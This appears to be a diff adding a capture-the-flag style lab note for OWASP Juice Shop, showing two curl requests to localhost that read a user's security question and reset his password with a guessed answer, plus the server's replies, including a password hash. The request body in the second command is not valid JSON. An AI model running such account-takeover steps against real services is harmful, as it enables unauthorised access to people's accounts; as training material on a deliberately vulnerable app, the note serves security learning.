@@ -1,0 +1,7 @@
+# A06 Insecure Design  --  reset Jim's password via guessable security question  (tool: curl)
+
+$ curl -s 'http://localhost:3000/rest/user/security-question?email=jim@juice-sh.op'
+{"question":{"id":1,"question":"Your eldest siblings middle name?","createdAt":"2026-12-27T08:33:15.619Z","updatedAt":"2026-12-27T08:33:15.619Z"}}
+
+$ curl -s http://localhost:3000/rest/user/reset-password -d '{email:jim, answer:Samuel, new:Resetpass1!}'
+{"user":{"id":2,"username":"","email":"jim@juice-sh.op","password":"e90073734f01d49bff82c840ade569b2","role":"customer","deluxeToken":"","lastLoginIp":"","profileImage":"assets/public/images/uploads/default.svg","totpSecret":"","isActive":true,"createdAt":"2026-12-27T08:33:15.747Z","updatedAt":"2026-12-27T08:42:56.679Z","deletedAt":null}}
